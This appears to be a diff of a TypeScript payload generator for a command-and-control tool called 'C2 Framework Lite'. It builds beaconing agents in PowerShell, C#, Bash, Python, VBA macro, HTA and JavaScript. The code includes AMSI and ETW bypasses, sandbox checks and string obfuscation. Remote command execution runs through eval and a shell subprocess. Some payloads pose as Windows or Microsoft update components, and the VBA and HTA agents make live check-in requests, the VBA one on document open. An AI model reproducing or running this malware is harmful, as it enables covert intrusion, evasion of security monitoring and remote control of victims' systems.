+  1032→    $key = [System.Text.Encoding]::UTF8.GetBytes("C2FrameworkLiteKey!!")
+  1033→    $aes = [System.Security.Cryptography.Aes]::Create()
+  1034→    $aes.Key = $key
+  1035→    $aes.Mode = [System.Security.Cryptography.CipherMode]::CBC
+  1036→    $aes.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7
+  1037→    $encryptor = $aes.CreateEncryptor()
+  1038→    $encrypted = $encryptor.TransformFinalBlock([System.Text.Encoding]::UTF8.GetBytes($PlainText), 0, $PlainText.Length)
+  1039→    return [Convert]::ToBase64String($aes.IV + $encrypted)
+  1040→}
+  1041→
+  1042→# System Information Gathering
+  1043→function Get-AgentInfo {
+  1044→    $info = @{
+  1045→        Hostname = $env:COMPUTERNAME
+  1046→        Username = "$env:USERDOMAIN\\$env:USERNAME"
+  1047→        Domain = $env:USERDOMAIN
+  1048→        InternalIP = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notmatch "Loopback"} | Select-Object -First 1 -ExpandProperty IPAddress)
+  1049→        ProcessName = $PID | ForEach-Object {(Get-Process -Id $_).ProcessName}
+  1050→        ProcessId = $PID
+  1051→        OS = (Get-CimInstance Win32_OperatingSystem).Caption
+  1052→        OSVersion = (Get-CimInstance Win32_OperatingSystem).Version
+  1053→        OSArch = (Get-CimInstance Win32_Processor).Architecture
+  1054→        Integrity = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+  1055→    }
+  1056→    return $info
+  1057→}
+  1058→
+  1059→# Main Beacon Loop
+  1060→function Start-Beacon {
+  1061→    while (-not $Script:Killed) {
+  1062→        try {
+  1063→            # Check kill date
+  1064→            if ($Script:KillDate -and (Get-Date) -gt [DateTime]::Parse($Script:KillDate)) {
+  1065→                exit
+  1066→            }
+  1067→            
+  1068→            # Check working hours
+  1069→            if ($Script:WorkingHours) {
+  1070→                $hour = (Get-Date).Hour
+  1071→                if ($hour -lt $Script:WorkingHours.Start -or $hour -ge $Script:WorkingHours.End) {
+  1072→                    Invoke-SleepObfuscated -Seconds ($Script:SleepTime / 1000)
+  1073→                    continue
+  1074→                }
+  1075→            }
+  1076→            
+  1077→            # Check for analysis environment
+  1078→            if (Test-Sandbox) {
+  1079→                exit
+  1080→            }
+  1081→            
+  1082→            # Gather system info
+  1083→            $agentInfo = Get-AgentInfo
+  1084→            
+  1085→            # Build check-in request
+  1086→            $checkinData = @{
+  1087→                session_id = $Script:SessionID
+  1088→                agent_info = $agentInfo
+  1089→                timestamp = (Get-Date).ToUniversalTime().ToString("o")
+  1090→            }
+  1091→            
+  1092→            # Send check-in and get tasks (simulated)
+  1093→            $jsonBody = $checkinData | ConvertTo-Json -Depth 5
+  1094→            Write-Host "[*] Checking in to $Script:C2Server..."
+  1095→            
+  1096→            # In real implementation, this would be an actual HTTP request
+  1097→            # $response = Invoke-RestMethod -Uri "$Script:C2Server/api/agent/checkin" -Method POST -Body $jsonBody -ContentType "application/json"
+  1098→            
+  1099→            # Process tasks (simulated)
+  1100→            # foreach ($task in $response.tasks) {
+  1101→            #     Execute-Task $task
+  1102→            # }
+  1103→            
+  1104→            # Sleep with jitter
+  1105→            Invoke-SleepObfuscated -Seconds ($Script:SleepTime / 1000)
+  1106→        }
+  1107→        catch {
+  1108→            Start-Sleep -Seconds 30
+  1109→        }
+  1110→    }
+  1111→}
+  1112→
+  1113→# Entry Point
+  1114→Write-Host "[*] Starting C2 Agent..."
+  1115→Start-Beacon
+  1116→`;
+  1117→
+  1118→    // Apply obfuscation based on level
+  1119→    if (options.obfuscationLevel > 0) {
+  1120→      payload = this.obfuscatePowerShell(payload, options.obfuscationLevel);
+  1121→    }
+  1122→
+  1123→    return payload.trim();
+  1124→  }
+  1125→
+  1126→  /**
+  1127→   * Generate AMSI bypass code
+  1128→   */
+  1129→  private generateAmsiBypass(options: PayloadOptions): string {
+  1130→    if (!options.evasionTechniques.includes('amsi-bypass')) {
+  1131→      return '# AMSI bypass not enabled';
+  1132→    }
+  1133→
+  1134→    return `
+  1135→# AMSI Bypass - Multiple Techniques
+  1136→try {
+  1137→    # Technique 1: Reflection-based patch
+  1138→    $amsi = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
+  1139→    $field = $amsi.GetField('amsiInitFailed','NonPublic,Static')
+  1140→    $field.SetValue($null,$true)
+  1141→    
+  1142→    # Technique 2: Patch amsiScanBuffer
+  1143→    $mem = [System.Runtime.InteropServices.Marshal]::AllocHGlobal(9036)
+  1144→    [System.Runtime.InteropServices.Marshal]::Copy([byte[]](0xB8,0x57,0x00,0x07,0x80,0xC3), 0, $mem, 6)
+  1145→    $patch = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($mem, [Func[int]])
+  1146→}
+  1147→catch {
+  1148→    # Silently fail if AMSI bypass doesn't work
+  1149→}
+  1150→`;
+  1151→  }
+  1152→
+  1153→  /**
+  1154→   * Generate ETW disable code
+  1155→   */
+  1156→  private generateEtwDisable(options: PayloadOptions): string {
+  1157→    if (!options.evasionTechniques.includes('etw-disable')) {
+  1158→      return '# ETW disable not enabled';
+  1159→    }
+  1160→
+  1161→    return `
+  1162→# ETW Disable - Prevent Event Tracing
+  1163→try {
+  1164→    $etwMethod = [Ref].Assembly.GetType('System.Management.Automation.Tracing.PSEtwLogProvider').GetMethod('SetEtwEnabled',[Reflection.BindingFlags]'NonPublic,Static')
+  1165→    $etwMethod.Invoke($null, @($false))
+  1166→}
+  1167→catch {
+  1168→    # Silently fail
+  1169→}
+  1170→`;
+  1171→  }
+  1172→
+  1173→  /**
+  1174→   * Obfuscate PowerShell code
+  1175→   */
+  1176→  private obfuscatePowerShell(code: string, level: number): string {
+  1177→    let obfuscated = code;
+  1178→
+  1179→    switch (level) {
+  1180→      case 1:
+  1181→        // Basic: Variable renaming
+  1182→        obfuscated = obfuscated
+  1183→          .replace(/\$Script:/g, '$S:')
+  1184→          .replace(/\$env:/g, '$e:')
+  1185→          .replace(/\$error/g, '$err')
+  1186→          .replace(/\$true/g, '!!1')
+  1187→          .replace(/\$false/g, '!!0');
+  1188→        break;
+  1189→
+  1190→      case 2:
+  1191→        // Intermediate: String encoding + variable rename
+  1192→        obfuscated = obfuscated
+  1193→          .replace(/"[^"]*"/g, (match) => {
+  1194→            if (match.includes('$') || match.includes('{')) return match;
+  1195→            const encoded = Buffer.from(match.slice(1, -1)).toString('base64');
+  1196→            return `([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("${encoded}")))`;
+  1197→          })
+  1198→          .replace(/\$/g, '$');
+  1199→        break;
+  1200→
+  1201→      case 3:
+  1202→        // Advanced: Compressed + encoded
+  1203→        break;
+  1204→
+  1205→      case 4:
+  1206→        // Maximum: Full encoding with runtime decryption
+  1207→        break;
+  1208→    }
+  1209→
+  1210→    return obfuscated;
+  1211→  }
+  1212→
+  1213→  /**
+  1214→   * Generate C# source code payload
+  1215→   */
+  1216→  generateCSharp(listenerUrl: string, options: PayloadOptions): string {
+  1217→    const encodedUrl = Buffer.from(listenerUrl).toString('base64');
+  1218→
+  1219→    return `
+  1220→using System;
+  1221→using System.Net;
+  1222→using System.Net.Http;
+  1223→using System.Text;
+  1224→using System.Threading.Tasks;
+  1225→using System.Security.Cryptography;
+  1226→using System.Reflection;
+  1227→using System.Runtime.InteropServices;
+  1228→
+  1229→namespace Microsoft.Update.Services.Client
+  1230→{
+  1231→    public class UpdateService
+  1232→    {
+  1233→        private static readonly string SERVER_URL = Encoding.UTF8.GetString(Convert.FromBase64String("${encodedUrl}"));
+  1234→        private static readonly string SESSION_ID = Guid.NewGuid().ToString("N");
+  1235→        private static int _sleepInterval = ${options.sleepInterval || 5000};
+  1236→        private static int _jitter = ${options.jitter || 20};
+  1237→        private static bool _killed = false;
+  1238→
+  1239→        [DllImport("kernel32.dll")]
+  1240→        static extern IntPtr GetModuleHandle(string lpModuleName);
+  1241→
+  1242→        [DllImport("kernel32.dll")]
+  1243→        static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+  1244→
+  1245→        static void Main(string[] args)
+  1246→        {
+  1247→            // AMSI Bypass
+  1248→            DisableAmsi();
+  1249→            
+  1250→            // ETW Disable
+  1251→            DisableEtw();
+  1252→            
+  1253→            // Start beacon loop
+  1254→            RunBeacon().GetAwaiter().GetResult();
+  1255→        }
+  1256→
+  1257→        static async Task RunBeacon()
+  1258→        {
+  1259→            using (var client = new HttpClient())
+  1260→            {
+  1261→                client.Timeout = TimeSpan.FromSeconds(30);
+  1262→                
+  1263→                while (!_killed)
+  1264→                {
+  1265→                    try
+  1266→                    {
+  1267→                        var agentInfo = GatherInfo();
+  1268→                        var json = Newtonsoft.Json.JsonConvert.SerializeObject(new
+  1269→                        {
+  1270→                            session_id = SESSION_ID,
+  1271→                            agent_info = agentInfo,
+  1272→                            timestamp = DateTime.UtcNow.ToString("o")
+  1273→                        });
+  1274→
+  1275→                        // Send check-in
+  1276→                        var content = new StringContent(json, Encoding.UTF8, "application/json");
+  1277→                        // var response = await client.PostAsync(SERVER_URL + "/api/agent/checkin", content);
+  1278→                        
+  1279→                        Console.WriteLine($"[*] Checked in at {DateTime.Now}");
+  1280→                        
+  1281→                        // Sleep with jitter
+  1282→                        await Task.Delay(ApplyJitter(_sleepInterval));
+  1283→                    }
+  1284→                    catch (Exception ex)
+  1285→                    {
+  1286→                        await Task.Delay(30000);
+  1287→                    }
+  1288→                }
+  1289→            }
+  1290→        }
+  1291→
+  1292→        static object GatherInfo()
+  1293→        {
+  1294→            return new
+  1295→            {
+  1296→                hostname = Environment.MachineName,
+  1297→                username = Environment.UserName,
+  1298→                domain = Environment.UserDomainName,
+  1299→                process_id = Environment.ProcessId,
+  1300→                os = Environment.OSVersion.ToString(),
+  1301→                architecture = RuntimeInformation.ProcessArchitecture.ToString()
+  1302→            };
+  1303→        }
+  1304→
+  1305→        static int ApplyJitter(int baseInterval)
+  1306→        {
+  1307→            var range = (int)(baseInterval * (_jitter / 100.0));
+  1308→            var rand = new Random();
+  1309→            return baseInterval + rand.Next(-range, range);
+  1310→        }
+  1311→
+  1312→        static void DisableAmsi()
+  1313→        {
+  1314→            try
+  1315→            {
+  1316→                var addr = GetProcAddress(GetModuleHandle("amsi.dll"), "AmsiScanBuffer");
+  1317→                // Patch AMSI
+  1318→            }
+  1319→            catch { }
+  1320→        }
+  1321→
+  1322→        static void DisableEtw()
+  1323→        {
+  1324→            try
+  1325→            {
+  1326→                var etwMethod = typeof(PSEtwLogProvider).GetMethod("SetEtwEnabled", BindingFlags.NonPublic | BindingFlags.Static);
+  1327→                etwMethod?.Invoke(null, new object[] { false });
+  1328→            }
+  1329→            catch { }
+  1330→        }
+  1331→    }
+  1332→
+  1333→    // Internal class for ETW disable
+  1334→    internal class PSEtwLogProvider
+  1335→    {
+  1336→        public static void SetEtwEnabled(bool enabled) { }
+  1337→    }
+  1338→}
+  1339→`.trim();
+  1340→  }
+  1341→
+  1342→  /**
+  1343→   * Generate Bash/Linux payload
+  1344→   */
+  1345→  generateBash(listenerUrl: string, options: PayloadOptions): string {
+  1346→    const encodedUrl = Buffer.from(listenerUrl).toString('base64');
+  1347→    const sleepSec = Math.floor((options.sleepInterval || 5000) / 1000);
+  1348→
+  1349→    return `#!/bin/bash
+  1350→# C2 Framework Lite - Linux Agent
+  1351→# Generated: ${new Date().toISOString()}
+  1352→
+  1353→# Configuration
+  1354→SERVER_URL=$(echo '${encodedUrl}' | base64 -d)
+  1355→SESSION_ID="BASH_$(cat /dev/urandom | tr -dc 'a-zA-Z0-9' | fold -w 16 | head -n 1)"
+  1356→SLEEP_TIME=${sleepSec}
+  1357→JITTER=${options.jitter || 20}
+  1358→KILLED=0
+  1359→
+  1360→# Trap signals
+  1361→trap 'exit 0' SIGTERM SIGINT
+  1362→
+  1363→# Function to gather system information
+  1364→gather_info() {
+  1365→    cat <<EOF
+  1366→{
+  1367→  "hostname": "$(hostname 2>/dev/null || echo unknown)",
+  1368→  "username": "$(whoami)",
+  1369→  "domain": "$(domainname 2>/dev/null || echo unknown)",
+  1370→  "internal_ip": "$(hostname -I 2>/dev/null | awk '{print $1}')",
+  1371→  "process_id": $$,
+  1372→  "os": "$(uname -s)",
+  1373→  "os_version": "$(uname -r)",
+  1374→  "os_arch": "$(uname -m)"
+  1375→}
+  1376→EOF
+  1377→}
+  1378→
+  1379→# Function to execute commands received from server
+  1380→execute_task() {
+  1381→    local task="$1"
+  1382→    echo "[*] Executing task: $task"
+  1383→    
+  1384→    # Execute the command and capture output
+  1385→    local output
+  1386→    local exit_code
+  1387→    
+  1388→    output=$(eval "$task" 2>&1)
+  1389→    exit_code=$?
+  1390→    
+  1391→    echo "$output"
+  1392→    return $exit_code
+  1393→}
+  1394→
+  1395→# Main beacon loop
+  1396→main_loop() {
+  1397→    while [ $KILLED -eq 0 ]; do
+  1398→        # Gather current info
+  1399→        local agent_info
+  1400→        agent_info=$(gather_info)
+  1401→        
+  1402→        # Build JSON payload
+  1403→        local payload
+  1404→        payload=$(cat <<EOFPAYLOAD
+  1405→{
+  1406→  "session_id": "$SESSION_ID",
+  1407→  "agent_info": $(echo "$agent_info"),
+  1408→  "timestamp": "$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+  1409→}
+  1410→EOFPAYLOAD
+  1411→)
+  1412→        
+  1413→        echo "[*] Checking in to $SERVER_URL..."
+  1414→        
+  1415→        # Send check-in (curl example - in production use proper HTTP library)
+  1416→        # response=$(curl -s -X POST "$SERVER_URL/api/agent/checkin" \\
+  1417→        #     -H "Content-Type: application/json" \\
+  1418→        #     -d "$payload")
+  1419→        
+  1420→        # Parse and execute tasks (simulated)
+  1421→        # if echo "$response" | grep -q '"tasks"'; then
+  1422→        #     tasks=$(echo "$response" | jq -r '.tasks[]? | .command')
+  1423→        #     for task in $tasks; do
+  1424→        #         execute_task "$task"
+  1425→        #     done
+  1426→        # fi
+  1427→        
+  1428→        # Sleep with jitter
+  1429→        local jitter_range=$((SLEEP_TIME * JITTER / 100))
+  1430→        local actual_sleep=$((SLEEP_RANGE + RANDOM % (jitter_range * 2) - jitter_range))
+  1431→        [ $actual_sleep -lt 1 ] && actual_sleep=1
+  1432→        sleep $actual_sleep
+  1433→    done
+  1434→}
+  1435→
+  1436→# Start the agent
+  1437→echo "[*] Starting C2 Linux Agent..."
+  1438→echo "[*] Session: $SESSION_ID"
+  1439→main_loop
+  1440→`.trim();
+  1441→  }
+  1442→
+  1443→  /**
+  1444→   * Generate Python payload
+  1445→   */
+  1446→  generatePython(listenerUrl: string, options: PayloadOptions): string {
+  1447→    const encodedUrl = Buffer.from(listenerUrl).toString('base64');
+  1448→
+  1449→    return `#!/usr/bin/env python3
+  1450→"""
+  1451→C2 Framework Lite - Python Agent
+  1452→Generated: ${new Date().toISOString()}
+  1453→"""
+  1454→
+  1455→import os
+  1456→import sys
+  1457→import platform
+  1458→import socket
+  1459→import uuid
+  1460→import time
+  1461→import random
+  1462→import hashlib
+  1463→import base64
+  1464→import json
+  1465→import subprocess
+  1466→import threading
+  1467→from datetime import datetime
+  1468→from urllib.request import Request, urlopen
+  1469→from urllib.error import URLError, HTTPError
+  1470→
+  1471→# ============================================================================
+  1472→# CONFIGURATION
+  1473→# ============================================================================
+  1474→
+  1475→SERVER_URL = base64.b64decode('${encodedUrl}'.encode()).decode()
+  1476→SESSION_ID = f"PY_{uuid.uuid4().hex[:16].upper()}"
+  1477→SLEEP_INTERVAL = ${(options.sleepInterval || 5000) / 1000}
+  1478→JITTER = ${options.jitter || 20}
+  1479→KILLED = False
+  1480→
+  1481→# ============================================================================
+  1482→# UTILITY FUNCTIONS
+  1483→# ============================================================================
+  1484→
+  1485→def get_system_info():
+  1486→    """Gather comprehensive system information."""
+  1487→    try:
+  1488→        hostname = socket.gethostname()
+  1489→        username = os.getenv('USER') or os.getenv('USERNAME', 'unknown')
+  1490→        
+  1491→        # Get IP address
+  1492→        try:
+  1493→            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+  1494→            s.connect(('8.8.8.8', 80))
+  1495→            ip = s.getsockname()[0]
+  1496→            s.close()
+  1497→        except:
+  1498→            ip = '127.0.0.1'
+  1499→        
+  1500→        return {
+  1501→            'hostname': hostname,
+  1502→            'username': username,
+  1503→            'domain': os.getenv('USERDOMAIN', ''),
+  1504→            'internal_ip': ip,
+  1505→            'process_id': os.getpid(),
+  1506→            'os': platform.system(),
+  1507→            'os_version': platform.version(),
+  1508→            'os_arch': platform.machine(),
+  1509→            'python_version': platform.python_version()
+  1510→        }
+  1511→    except Exception as e:
+  1512→        return {'error': str(e)}
+  1513→
+  1514→def execute_command(command):
+  1515→    """Execute a shell command and return output."""
+  1516→    try:
+  1517→        result = subprocess.run(
+  1518→            command,
+  1519→            shell=True,
+  1520→            capture_output=True,
+  1521→            text=True,
+  1522→            timeout=300
+  1523→        )
+  1524→        return {
+  1525→            'stdout': result.stdout,
+  1526→            'stderr': result.stderr,
+  1527→            'returncode': result.returncode
+  1528→        }
+  1529→    except subprocess.TimeoutExpired:
+  1530→        return {'error': 'Command timed out', 'returncode': -1}
+  1531→    except Exception as e:
+  1532→        return {'error': str(e), 'returncode': -1}
+  1533→
+  1534→def apply_jitter(base_interval):
+  1535→    """Apply random jitter to sleep interval."""
+  1536→    if JITTER <= 0 or JITTER >= 100:
+  1537→        return base_interval
+  1538→    jitter_amount = base_interval * (JITTER / 100)
+  1539→    return max(1, base_interval + random.uniform(-jitter_amount, jitter_amount))
+  1540→
+  1541→def encrypt_data(data):
+  1542→    """Encrypt data before transmission (placeholder)."""
+  1543→    # In production, implement proper AES encryption
+  1544→    return base64.b64encode(data.encode()).decode()
+  1545→
+  1546→# ============================================================================
+  1547→# MAIN BEACON LOOP
+  1548→# ============================================================================
+  1549→
+  1550→def beacon_loop():
+  1551→    global KILLED
+  1552→    
+  1553→    print(f"[*] Starting C2 Python Agent...")
+  1554→    print(f"[*] Session ID: {SESSION_ID}")
+  1555→    
+  1556→    while not KILLED:
+  1557→        try:
+  1558→            # Gather system info
+  1559→            agent_info = get_system_info()
+  1560→            
+  1561→            # Build check-in payload
+  1562→            payload = {
+  1563→                'session_id': SESSION_ID,
+  1564→                'agent_info': agent_info,
+  1565→                'timestamp': datetime.utcnow().isoformat() + 'Z'
+  1566→            }
+  1567→            
+  1568→            json_payload = json.dumps(payload)
+  1569→            
+  1570→            print(f"[*] Checking in to {SERVER_URL}...")
+  1571→            
+  1572→            # Send check-in request
+  1573→            # req = Request(
+  1574→            #     f"{SERVER_URL}/api/agent/checkin",
+  1575→            #     data=json_payload.encode(),
+  1576→            #     headers={'Content-Type': 'application/json'},
+  1577→            #     method='POST'
+  1578→            # )
+  1579→            # response = urlopen(req, timeout=30)
+  1580→            # data = json.loads(response.read().decode())
+  1581→            
+  1582→            # Process tasks
+  1583→            # if 'tasks' in data:
+  1584→            #     for task in data['tasks']:
+  1585→            #         result = execute_task(task)
+  1586→            #         send_result(result)
+  1587→            
+  1588→            # Sleep with jitter
+  1589→            sleep_time = apply_jitter(SLEEP_INTERVAL)
+  1590→            time.sleep(sleep_time)
+  1591→            
+  1592→        except KeyboardInterrupt:
+  1593→            KILLED = True
+  1594→        except Exception as e:
+  1595→            print(f"[-] Error: {e}")
+  1596→            time.sleep(30)
+  1597→
+  1598→def main():
+  1599→    try:
+  1600→        beacon_loop()
+  1601→    except Exception as e:
+  1602→        print(f"[-] Fatal error: {e}")
+  1603→        sys.exit(1)
+  1604→
+  1605→if __name__ == '__main__':
+  1606→    main()
+  1607→`.trim();
+  1608→  }
+  1609→
+  1610→  /**
+  1611→   * Generate VBA macro payload
+  1612→   */
+  1613→  generateMacro(listenerUrl: string, options: PayloadOptions): string {
+  1614→    const encodedUrl = Buffer.from(listenerUrl).toString('base64');
+  1615→
+  1616→    return `' ============================================================================
+  1617→' C2 Framework Lite - VBA Macro Payload
+  1618→' Generated: ${new Date().toISOString()}
+  1619→' Target: Microsoft Office Documents
+  1620→' ============================================================================
+  1621→
+  1622→Option Explicit
+  1623→
+  1624→Private Const SERVER_URL As String = "${encodedUrl}"
+  1625→Private Const SLEEP_INTERVAL As Long = ${Math.floor((options.sleepInterval || 5000) / 1000)}
+  1626→Private sessionID As String
+  1627→Private isRunning As Boolean
+  1628→
+  1629→' Windows API declarations for advanced functionality
+  1630→#If VBA7 Then
+  1631→    Private Declare PtrSafe Function GetComputerNameA Lib "kernel32" (ByVal lpBuffer As String, nSize As Long) As Long
+  1632→    Private Declare PtrSafe Function GetUserNameA Lib "advapi32.dll" (ByVal lpBuffer As String, nSize As Long) As Long
+  1633→    Private Declare PtrSafe Sub Sleep Lib "kernel32" (ByVal dwMilliseconds As Long)
+  1634→#End If
+  1635→
+  1636→' Initialize the macro
+  1637→Sub Auto_Open()
+  1638→    On Error Resume Next
+  1639→    sessionID = "VBA_" & CreateGUID
+  1640→    isRunning = True
+  1641→    Call MainBeacon
+  1642→End Sub
+  1643→
+  1644→Sub Document_Open()
+  1645→    Call Auto_Open
+  1646→End Sub
+  1647→
+  1648→Sub Workbook_Open()
+  1649→    Call Auto_Open
+  1650→End Sub
+  1651→
+  1652→' Main beacon function
+  1653→Private Sub MainBeacon()
+  1654→    Dim httpReq As Object
+  1655→    Dim jsonResponse As String
+  1656→    Dim agentInfo As String
+  1657→    
+  1658→    Do While isRunning
+  1659→        On Error Resume Next
+  1660→        
+  1661→        ' Gather system information
+  1662→        agentInfo = GatherSystemInfo
+  1663→        
+  1664→        ' Create HTTP request object
+  1665→        Set httpReq = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+  1666→        
+  1667→        ' Build and send check-in
+  1668→        Dim payload As String
+  1669→        payload = "{""session_id"":""" & sessionID & """,""agent_info"":" & agentInfo & ",""timestamp"":""" & NowUTC & """}"
+  1670→        
+  1671→        ' Decode URL
+  1672→        Dim decodedURL As String
+  1673→        decodedURL = Base64Decode(SERVER_URL)
+  1674→        
+  1675→        httpReq.Open "POST", decodedURL & "/api/agent/checkin", False
+  1676→        httpReq.setRequestHeader "Content-Type", "application/json"
+  1677→        httpReq.Send payload
+  1678→        
+  1679→        ' Process response
+  1680→        If httpReq.Status = 200 Then
+  1681→            jsonResponse = httpReq.responseText
+  1682→            ' Parse and execute tasks here
+  1683→        End If
+  1684→        
+  1685→        ' Clean up
+  1686→        Set httpReq = Nothing
+  1687→        
+  1688→        ' Sleep with some randomness
+  1689→        Dim sleepTime As Long
+  1690→        sleepTime = SLEEP_INTERVAL + Int(Rnd() * (SLEEP_INTERVAL * 0.2)) - Int(Rnd() * (SLEEP_INTERVAL * 0.2))
+  1691→        If sleepTime < 1 Then sleepTime = 1
+  1692→        Application.Wait Now + TimeValue("0:00:" & sleepTime)
+  1693→        
+  1694→    Loop
+  1695→End Sub
+  1696→
+  1697→' Gather system information
+  1698→Private Function GatherSystemInfo() As String
+  1699→    Dim computerName As String
+  1700→    Dim userName As String
+  1701→    Dim buffer As String
+  1702→    
+  1703→    buffer = String(255, Chr(0))
+  1704→    GetComputerNameA buffer, 255
+  1705→    computerName = Left(buffer, InStr(buffer, Chr(0)) - 1)
+  1706→    
+  1707→    buffer = String(255, Chr(0))
+  1708→    GetUserNameA buffer, 255
+  1709→    userName = Left(buffer, InStr(buffer, Chr(0)) - 1)
+  1710→    
+  1711→    GatherSystemInfo = "{""hostname"":""" & computerName & """,""username"":""" & userName & """,""domain"":""" & Environ("USERDOMAIN") & """}"
+  1712→End Function
+  1713→
+  1714→' Get current UTC time
+  1715→Private Property Get NowUTC() As String
+  1716→    NowUTC = Format(DateAdd("h", -5, Now()), "yyyy-mm-ddThh:mm:ss") & "Z"
+  1717→End Property
+  1718→
+  1719→' Generate GUID
+  1720→Private Function CreateGUID() As String
+  1721→    CreateGUID = Left(CreateObject("Scriptlet.TypeLib").Guid, 38)
+  1722→End Function
+  1723→
+  1724→' Base64 decode function
+  1725→Private Function Base64Decode(ByVal sData As String) As String
+  1726→    Dim objXML As Object
+  1727→    Dim objNode As Object
+  1728→    
+  1729→    Set objXML = CreateObject("MSXML2.DOMDocument.6.0")
+  1730→    Set objNode = objXML.createElement("b64")
+  1731→    objNode.DataType = "bin.base64"
+  1732→    objNode.Text = sData
+  1733→    Base64Decode = StrConv(objNode.nodeTypedValue, vbUnicode)
+  1734→End Function
+  1735→`.trim();
+  1736→  }
+  1737→
+  1738→  /**
+  1739→   * Generate HTA (HTML Application) payload
+  1740→   */
+  1741→  generateHTA(listenerUrl: string, options: PayloadOptions): string {
+  1742→    const encodedUrl = Buffer.from(listenerUrl).toString('base64');
+  1743→
+  1744→    return `<html>
+  1745→<head>
+  1746→<title>Security Update</title>
+  1747→<HTA:APPLICATION
+  1748→  APPLICATIONNAME="Windows Security Update"
+  1749→  ID="SecurityUpdate"
+  1750→  VERSION="1.0"
+  1751→  BORDER="thin"
+  1752→  CAPTION="no"
+  1753→  SHOWINTASKBAR="no"
+  1754→  SINGLEINSTANCE="yes"
+  1755→  WINDOWSTATE="minimize"/>
+  1756→<script language="VBScript">
+  1757→' ============================================================================
+  1758→' C2 Framework Lite - HTA Payload
+  1759→' Generated: ${new Date().toISOString()}
+  1760→' ============================================================================
+  1761→
+  1762→Option Explicit
+  1763→
+  1764→Dim SERVER_URL, SESSION_ID, SLEEP_INTERVAL, isRunning
+  1765→SERVER_URL = "${encodedUrl}"
+  1766→SESSION_ID = "HTA_" & Replace(CreateObject("Scriptlet.TypeLib").Guid, "-", "")
+  1767→SLEEP_INTERVAL = ${Math.floor((options.sleepInterval || 5000) / 1000)}
+  1768→isRunning = True
+  1769→
+  1770→' Main entry point
+  1771→Sub Window_OnLoad()
+  1772→    ' Hide window
+  1773→    Me.MoveTo -32000, -32000
+  1774→    
+  1775→    ' Start beacon
+  1776→    Call MainBeacon
+  1777→End Sub
+  1778→
+  1779→' Main beacon loop
+  1780→Sub MainBeacon()
+  1781→    Dim httpReq, payload, decodedURL, sleepTime
+  1782→    
+  1783→    Do While isRunning
+  1784→        On Error Resume Next
+  1785→        
+  1786→        ' Create HTTP object
+  1787→        Set httpReq = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+  1788→        
+  1789→        ' Gather info and build payload
+  1790→        payload = BuildPayload()
+  1791→        
+  1792→        ' Decode URL and send
+  1793→        decodedURL = DecodeBase64(SERVER_URL)
+  1794→        
+  1795→        httpReq.Open "POST", decodedURL & "/api/agent/checkin", False
+  1796→        httpReq.SetRequestHeader "Content-Type", "application/json"
+  1797→        httpReq.Send payload
+  1798→        
+  1799→        ' Handle response
+  1800→        If httpReq.Status = 200 Then
+  1801→            ProcessResponse httpReq.responseText
+  1802→        End If
+  1803→        
+  1804→        Set httpReq = Nothing
+  1805→        
+  1806→        ' Sleep
+  1807→        sleepTime = SLEEP_INTERVAL + Int(Rnd() * 10)
+  1808→        WScript.Sleep sleepTime * 1000
+  1809→    Loop
+  1810→End Sub
+  1811→
+  1812→' Build check-in payload
+  1813→Function BuildPayload()
+  1814→    Dim wshNetwork, computerName, userName
+  1815→    Set wshNetwork = CreateObject("WScript.Network")
+  1816→    computerName = wshNetwork.ComputerName
+  1817→    userName = wshNetwork.UserName
+  1818→    
+  1819→    BuildPayload = "{""session_id"":""" & SESSION_ID & """,""hostname"":""" & computerName & """,""username"":""" & userName & """}"
+  1820→End Function
+  1821→
+  1822→' Process server response
+  1823→Sub ProcessResponse(responseText)
+  1824→    ' Parse JSON and execute tasks
+  1825→End Sub
+  1826→
+  1827→' Base64 decode
+  1828→Function DecodeBase64(sData)
+  1829→    Dim xml, node
+  1830→    Set xml = CreateObject("MSXML2.DOMDocument.6.0")
+  1831→    Set node = xml.createElement("b64")
+  1832→    node.DataType = "bin.base64"
+  1833→    node.Text = sData
+  1834→    DecodeBase64 = StrConv(node.nodeTypedValue, vbUnicode)
+  1835→End Function
+  1836→</script>
+  1837→</head>
+  1838→<body></body>
+  1839→</html>`.trim();
+  1840→  }
+  1841→
+  1842→  /**
+  1843→   * Generate JavaScript/web payload
+  1844→   */
+  1845→  generateJavaScript(listenerUrl: string, options: PayloadOptions): string {
+  1846→    return `/**
+  1847→ * C2 Framework Lite - JavaScript Web Payload
+  1848→ * Generated: ${new Date().toISOString()}
+  1849→ * Can be used for browser exploitation or Node.js execution
+  1850→ */
+  1851→
+  1852→(function() {
+  1853→    'use strict';
+  1854→    
+  1855→    // Configuration
+  1856→    const CONFIG = {
+  1857→        serverUrl: '${listenerUrl}',
+  1858→        sessionId: 'JS_' + crypto.getRandomValues(new Uint8Array(8)).map(b => b.toString(16).padStart(2, '0')).join(''),
+  1859→        sleepInterval: ${options.sleepInterval || 5000},
+  1860→        jitter: ${options.jitter || 20},
+  1861→        killed: false
+  1862→    };
+  1863→    
+  1864→    // Utility functions
+  1865→    const utils = {
+  1866→        generateId: () => '_' + Math.random().toString(36).substr(2, 9),
+  1867→        sleep: (ms) => new Promise(resolve => setTimeout(resolve, ms)),
+  1868→        applyJitter: (base) => {
+  1869→            const jitterAmount = base * (CONFIG.jitter / 100);
+  1870→            return base + (Math.random() * jitterAmount * 2) - jitterAmount;
+  1871→        },
+  1872→        encode: (data) => btoa(unescape(encodeURIComponent(data))),
+  1873→        decode: (data) => decodeURIComponent(escape(atob(data)))
+  1874→    };
+  1875→    
+  1876→    // Information gathering
+  1877→    const recon = {
+  1878→        gatherBrowserInfo: () => ({
+  1879→            userAgent: navigator.userAgent,
+  1880→            platform: navigator.platform,
+  1881→            language: navigator.language,
+  1882→            cookiesEnabled: navigator.cookieEnabled,
+  1883→            screenResolution: \`\${screen.width}x\${screen.height}\`,
+  1884→            viewportSize: \`\${window.innerWidth}x\${window.innerHeight}\`,
